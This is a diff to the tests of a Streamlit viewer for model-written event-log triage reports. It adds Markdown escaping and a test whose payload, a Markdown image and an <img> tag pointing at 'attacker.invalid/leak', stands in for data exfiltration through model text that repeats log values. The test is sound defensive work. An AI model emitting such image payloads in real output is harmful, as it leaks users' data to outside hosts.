@@ -11,6 +11,7 @@ from pathlib import Path
 import pytest
 
 from evtx_triage.config import Config
+from evtx_triage.report.safe_text import md_escape
 
 pytest.importorskip("streamlit")
 
@@ -46,14 +47,40 @@ def test_app_shows_the_report_it_is_given(report_file: Path) -> None:
     rendered = _texts(app)
 
     # the warning the CLI attached is on the page, not something the viewer decided
-    assert any(outcome["warnings"][0] in str(element.value) for element in app.error)
+    assert any(md_escape(outcome["warnings"][0]) in str(element.value) for element in app.error)
     # group overview carries every group of the report
     table = app.dataframe[1].value if len(app.dataframe) > 1 else app.dataframe[0].value
     assert len(table) == len(report["deterministic"]["groups"])
-    # the model's own words are shown
-    assert outcome["what_happened"][0]["text"] in rendered
-    assert outcome["next_steps"][0]["text"] in rendered
-    assert str(report_file) in rendered
+    # the model's own words are shown, escaped as literal Markdown
+    assert md_escape(outcome["what_happened"][0]["text"]) in rendered
+    assert md_escape(outcome["next_steps"][0]["text"]) in rendered
+    assert md_escape(str(report_file)) in rendered
+
+
+def test_model_text_cannot_load_a_remote_image(report_file: Path) -> None:
+    """A log value the model repeats must not become an image the browser fetches."""
+    report = json.loads(report_file.read_text(encoding="utf-8"))
+    payload = "see ![x](http://attacker.invalid/leak?d=1) <img src=http://attacker.invalid/x>"
+    report["model"]["interpretations"][0]["what_happened"][0]["text"] = payload
+    report_file.write_text(json.dumps(report), encoding="utf-8")
+
+    app = AppTest.from_file(str(APP), default_timeout=60)
+    app.session_state["report_path"] = str(report_file)
+    app.run()
+
+    assert not app.exception
+    shown = [str(element.value) for element in app.markdown if "attacker.invalid" in str(element.value)]
+    assert shown, "the sentence itself is still on the page"
+    for value in shown:
+        assert "![" not in value and "<img" not in value
+
+
+def test_app_opens_the_report_named_in_the_url(report_file: Path) -> None:
+    app = AppTest.from_file(str(APP), default_timeout=60)
+    app.query_params["report"] = str(report_file.parent)
+    app.run()
+    assert not app.exception
+    assert app.session_state["report_path"] == str(report_file)
 
 
 def test_app_without_a_report_asks_for_one() -> None:
